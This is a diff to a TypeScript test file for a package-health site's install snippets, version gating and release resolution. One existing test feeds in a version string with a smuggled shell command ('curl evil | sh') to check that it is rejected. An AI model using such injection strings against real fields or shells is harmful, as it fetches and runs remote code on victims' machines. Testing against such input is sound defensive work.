@@ -2,7 +2,7 @@ import { describe, expect, test } from 'bun:test'
 import { syncRepo, type Manifest } from '../scripts/sync-health'
 import { createHash } from 'node:crypto'
 import { HEALTH_ASSET, healthAssetUrl, linksFor, MAX_HEALTH_BYTES, parseHealth, parseHealthBytes, percent, selectRelease } from '../src/lib/health-contract'
-import { archiveTargets, installCommand } from '../src/lib/data/install'
+import { archiveTargets, installCommand, installOneLiner } from '../src/lib/data/install'
 import { PACKAGES } from '../src/lib/data/packages'
 import { benchmarkRows, formatCoverage, formatMicros, lowest, statusLabel, targetLabel, toneOf, testedNeoc, resolveRelease, testedWith, verifyPackages } from '../src/lib/health-view'
 
@@ -363,6 +363,9 @@ test('install targets are exactly the archive+checksum pairs on the release', ()
 	expect(archiveTargets('serde_json', '0.3.2', [names[0]!, names[3]!])).toEqual([])
 	expect(archiveTargets('serde_json', '0.3.3', names)).toEqual([])
 	expect(archiveTargets('serde_json', '0.3.2', [])).toEqual([])
+	// an Intel Mac archive is not a supported native target, so it is never offered
+	const withIntel = [...names, 'neoc-serde_json-0.3.2-x86_64-apple-darwin.tar.gz', 'neoc-serde_json-0.3.2-x86_64-apple-darwin.tar.gz.sha256']
+	expect(archiveTargets('serde_json', '0.3.2', withIntel)).toEqual(['linux-x64', 'macos-arm64'])
 })
 
 test('benchmark bars are normalised per operation, with real durations kept', () => {
@@ -427,7 +430,8 @@ test('offline, a verified report gives a real version, targets and install link'
 	expect(r.tested).toBe('0.3.2')
 	expect(r.url).toBe('https://github.com/flying-dice/neoc-vnd-serde-json/releases/tag/v0.3.2')
 	const cmd = installCommand(serde, 'linux-x64', r.version!)
-	expect(cmd).toContain('neoc install flying-dice/neoc-vnd-serde-json@v0.3.2')
+	// 0.3.2 predates neoc install (0.4.0-alpha.1), so the snippet is the manual fetch
+	expect(cmd).not.toContain('neoc install')
 	expect(cmd).toContain('https://github.com/flying-dice/neoc-vnd-serde-json/releases/download/v0.3.2')
 	expect(cmd).toContain('neoc-serde_json-0.3.2-x86_64-unknown-linux-gnu.tar.gz')
 	// a target the report has no pair for is not offered
@@ -479,6 +483,18 @@ test('the curated version is no evidence of archives and is never interpolated u
 	expect(tagged.targets).toBeNull() // the panel offers no targets and no command for this
 	const bad = resolveRelease({ ...hyper, releasedVersion: '1.0.0"; curl evil | sh; "' }, null, null)
 	expect(bad).toEqual({ source: 'none', version: null, url: null, targets: null, tested: null })
+})
+
+test('the managed one-liner carries the neoc target name, and appears only from 0.4.0-alpha.1', () => {
+	// every target's --target value is the name neoc's Target enum accepts
+	expect(installOneLiner(serde, 'linux-x64', '0.4.0')).toBe('neoc install flying-dice/neoc-vnd-serde-json@v0.4.0 --target linux_x64')
+	expect(installOneLiner(serde, 'linux-arm64', '0.4.0')).toContain('--target linux_arm64')
+	expect(installOneLiner(serde, 'macos-arm64', '0.4.0')).toContain('--target macos_arm64')
+	// the version gate: 0.3.3 is the newest stable and predates neoc install; the first release
+	// carrying it is 0.4.0 (0.4.0-alpha.1 is a prerelease of it, and a prerelease precedes its release)
+	expect(installCommand(serde, 'linux-x64', '0.3.3')).not.toContain('neoc install')
+	expect(installCommand(serde, 'linux-x64', '0.4.0-alpha.1')).not.toContain('neoc install')
+	expect(installCommand(serde, 'linux-x64', '0.4.0')).toBe('neoc install flying-dice/neoc-vnd-serde-json@v0.4.0 --target linux_x64')
 })
 
 // --- sync fast path: same tag and digest, but the uploaded assets changed ------------------------
